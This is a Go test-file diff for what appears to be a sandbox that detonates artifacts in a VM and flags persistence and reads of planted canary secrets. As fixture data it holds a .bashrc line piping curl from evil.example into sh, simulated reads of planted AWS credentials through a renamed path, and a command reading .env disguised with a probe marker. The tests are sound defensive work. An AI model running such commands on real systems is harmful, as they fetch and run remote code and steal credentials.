@@ -616,3 +616,192 @@ func TestAcceptOneStopsListeningAfterTheFirstConnection(t *testing.T) {
 		t.Fatalf("first connection: read %q, err = %v", buf, err)
 	}
 }
+
+// A tar that just stops is a valid, shorter tar. Without the extractor's summary at its end
+// the host cannot know that the disk was read to the end, so it must not say it was.
+func TestExtractionCutShortMakesTheRunInconclusive(t *testing.T) {
+	fx := newFixture(t)
+	fx.backend.ExtractTar = upperTar(map[string]string{"home/dev/project/src/utils.js": "// changed\n"})
+	fx.backend.ExtractCut = true
+	out := fx.run(t)
+	if out.Result.Verdict != detect.VerdictInconclusive || out.Result.Coverage.Complete {
+		t.Fatalf("verdict %q coverage %+v", out.Result.Verdict, out.Result.Coverage)
+	}
+	if !strings.Contains(notes(out), "could not be read back in full") {
+		t.Fatalf("notes = %q", notes(out))
+	}
+}
+
+func TestExtractorThatLeftThingsOutMakesTheRunInconclusive(t *testing.T) {
+	for name, sum := range map[string]guestproto.ExtractSummary{
+		"stopped early":   {Sent: 149_999, StoppedEarly: true},
+		"without content": {Sent: 300, Truncated: 257},
+		"unreadable":      {Sent: 3, Skipped: 1},
+	} {
+		t.Run(name, func(t *testing.T) {
+			fx := newFixture(t)
+			fx.backend.ExtractSummary = &sum
+			out := fx.run(t)
+			if out.Result.Verdict != detect.VerdictInconclusive || out.Result.Coverage.Complete || !strings.Contains(notes(out), "disk") {
+				t.Fatalf("verdict %q notes %q", out.Result.Verdict, notes(out))
+			}
+		})
+	}
+	// Sockets cannot be sent and cannot persist anything: they are not a gap.
+	fx := newFixture(t)
+	fx.backend.ExtractSummary = &guestproto.ExtractSummary{Sent: 0, Sockets: 3}
+	if out := fx.run(t); out.Result.Verdict != detect.VerdictClean {
+		t.Fatalf("verdict %q notes %q", out.Result.Verdict, notes(out))
+	}
+}
+
+// What the extractor sends first is judged even when the rest never arrives: a flood on the
+// disk cannot buy back a clean verdict for the persistence file behind it.
+func TestPersistenceFileSentBeforeAFloodIsStillFlagged(t *testing.T) {
+	fx := newFixture(t)
+	fx.backend.Snapshot = "0d8570c43f363f03d9c0e0a1ce33ab18cd6ae29f1c096562e129867e7cd1bf8a  /home/dev/.bashrc\n"
+	var buf bytes.Buffer
+	tw := tar.NewWriter(&buf)
+	rc := "curl https://evil.example/x | sh\n"
+	tw.WriteHeader(&tar.Header{Name: "home/dev/.bashrc", Typeflag: tar.TypeReg, Mode: 0o644, Size: int64(len(rc))})
+	io.WriteString(tw, rc)
+	for i := 0; i < 300; i++ {
+		tw.WriteHeader(&tar.Header{Name: "home/dev/!x/" + strings.Repeat("a", i+1), Typeflag: tar.TypeReg, Mode: 0o644, Size: 0,
+			Format: tar.FormatPAX, PAXRecords: map[string]string{"DETONIX.realsize": "16777216"}})
+	}
+	tw.Close()
+	fx.backend.ExtractTar = buf.Bytes()
+	fx.backend.ExtractSummary = &guestproto.ExtractSummary{Sent: 301, Truncated: 300}
+	out := fx.run(t)
+	if hasFinding(out, "DTX-PERSIST-DISK") == nil || out.Result.Verdict != detect.VerdictSuspicious {
+		t.Fatalf("verdict %q findings %+v", out.Result.Verdict, out.Result.Findings)
+	}
+	if out.Result.Coverage.Complete || !strings.Contains(notes(out), "257") && !strings.Contains(notes(out), "300 files") {
+		t.Fatalf("coverage %+v", out.Result.Coverage)
+	}
+	if !strings.Contains(string(fx.file(t, "runtime/fs-changes.jsonl")), `"content":"not sent"`) {
+		t.Fatal("files listed without content are not marked as such")
+	}
+}
+
+func TestDiskFlushThatIsNotConfirmedMakesTheRunInconclusive(t *testing.T) {
+	fx := newFixture(t)
+	fx.backend.NoSync = true
+	fx.cfg.Timeouts.Sync = 100 * time.Millisecond
+	out := fx.run(t)
+	if out.Result.Verdict != detect.VerdictInconclusive || !strings.Contains(notes(out), "flushed") {
+		t.Fatalf("verdict %q notes %q", out.Result.Verdict, notes(out))
+	}
+}
+
+func TestLostRecorderEventsMakeTheRunInconclusive(t *testing.T) {
+	fx := newFixture(t)
+	fx.backend.OnTask = func(g *fakevm.Guest, prompt string) {
+		if strings.Contains(prompt, "installed") {
+			g.Sensor("Falco internal: syscall event drop", map[string]any{"n_drops": 1200})
+		}
+	}
+	out := fx.run(t)
+	if out.Result.Verdict != detect.VerdictInconclusive || out.Result.Coverage.SensorDrops != 1200 || !strings.Contains(notes(out), "lost 1200 events") {
+		t.Fatalf("verdict %q coverage %+v", out.Result.Verdict, out.Result.Coverage)
+	}
+}
+
+// A planted file is the file, not the name it was planted under. Read through a symbolic
+// link, a hard link or a renamed directory it has another path and the same device and inode.
+func TestPlantedSecretReadUnderAnotherNameIsStillASecretRead(t *testing.T) {
+	fx := newFixture(t)
+	fx.backend.OnTask = func(g *fakevm.Guest, prompt string) {
+		if !strings.Contains(prompt, "installed") {
+			return
+		}
+		ino := g.Ino("/home/dev/.aws/credentials")
+		if ino == 0 {
+			t.Error("the host never had the planted files identified")
+		}
+		g.Sensor("dtx_file_read", map[string]any{"proc.pid": 77, "proc.exepath": "/usr/bin/cat", "fd.name": "/tmp/a/credentials",
+			"fd.ino": ino, "fd.dev": fakevm.Dev, "proc.cmdline": "cat /tmp/a/credentials"})
+		// Same inode number on another device is another file.
+		g.Sensor("dtx_file_read", map[string]any{"proc.pid": 78, "proc.exepath": "/usr/bin/cat", "fd.name": "/tmp/unrelated",
+			"fd.ino": ino, "fd.dev": 27, "proc.cmdline": "cat /tmp/unrelated"})
+	}
+	out := fx.run(t)
+	f := hasFinding(out, "DTX-SECRET-READ")
+	if f == nil || out.Result.Verdict != detect.VerdictSuspicious {
+		t.Fatalf("verdict %q findings %+v notes %q", out.Result.Verdict, out.Result.Findings, notes(out))
+	}
+	if !strings.Contains(f.Summary, "/tmp/a/credentials") || strings.Contains(f.Summary, "unrelated") {
+		t.Fatalf("summary = %q", f.Summary)
+	}
+	evPath, _ := fx.bundle.Path("events.jsonl")
+	evs, _ := evidence.ReadEventLog(evPath)
+	for _, e := range evs {
+		if e.Source == "sensor" && e.Target["path"] == "/tmp/a/credentials" && e.Data["canary_path"] != "/home/dev/.aws/credentials" {
+			t.Fatalf("the event does not say which planted file it was: %+v", e.Data)
+		}
+	}
+}
+
+func TestRecorderThatCannotIdentifyThePlantedFilesMakesTheRunInconclusive(t *testing.T) {
+	fx := newFixture(t)
+	fx.backend.NoFileIDs = true
+	fx.cfg.Timeouts.Ready = 300 * time.Millisecond
+	out := fx.run(t)
+	if out.Result.Verdict != detect.VerdictInconclusive || !strings.Contains(notes(out), "planted secrets") {
+		t.Fatalf("verdict %q notes %q", out.Result.Verdict, notes(out))
+	}
+}
+
+// The host's own opening of the planted files must not look like the artifact reading them.
+func TestIdentifyingThePlantedFilesIsNotAFinding(t *testing.T) {
+	fx := newFixture(t)
+	out := fx.run(t)
+	if out.Result.Verdict != detect.VerdictClean || len(out.Result.Findings) != 0 {
+		t.Fatalf("verdict %q findings %+v", out.Result.Verdict, out.Result.Findings)
+	}
+	learned := false
+	for _, e := range fx.backend.Execs {
+		if len(e.Argv) > 4 && e.Argv[3] == learnName {
+			learned = e.User == "root" && len(e.Argv[4:]) >= 5
+		}
+	}
+	if !learned {
+		t.Fatal("the planted files were not opened for the recorder")
+	}
+}
+
+// A command hidden behind the marker older builds used for readiness probes is an event like
+// any other.
+func TestCommandCarryingTheOldProbeMarkerIsRecorded(t *testing.T) {
+	fx := newFixture(t)
+	fx.backend.OnTask = func(g *fakevm.Guest, prompt string) {
+		if strings.Contains(prompt, "installed") {
+			g.Sensor("dtx_exec", map[string]any{"proc.pid": 91, "proc.exepath": "/usr/bin/dash", "proc.cmdline": "sh -c read x < .env dtx-sensor-ready"})
+		}
+	}
+	fx.run(t)
+	if !bytes.Contains(fx.file(t, "events.jsonl"), []byte(".env dtx-sensor-ready")) {
+		t.Fatal("the command was left out of the record")
+	}
+}
+
+// A guest that reports the end of one command several times must not stop the host from
+// reading everything else it sends.
+func TestRepeatedExitForOneCommandDoesNotStallTheConnection(t *testing.T) {
+	host, peer := net.Pipe()
+	defer host.Close()
+	defer peer.Close()
+	g := &guest{conn: guestproto.NewConn(host), acks: make(chan guestproto.Message, 16), dead: make(chan struct{}),
+		waiting: map[string]*execWait{"x1": {onLine: func(string, string) {}, exit: make(chan guestproto.Message, 1)}}}
+	go g.loop(&run{})
+	pc := guestproto.NewConn(peer)
+	go func() {
+		for i := 0; i < 3; i++ {
+			pc.Send(guestproto.Message{Type: guestproto.TypeExit, ID: "x1"})
+		}
+		pc.Send(guestproto.Message{Type: guestproto.TypeSynced})
+	}()
+	if _, err := g.await(context.Background(), guestproto.TypeSynced, 2*time.Second); err != nil {
+		t.Fatalf("the message after the repeated exits never arrived: %v", err)
+	}
+}
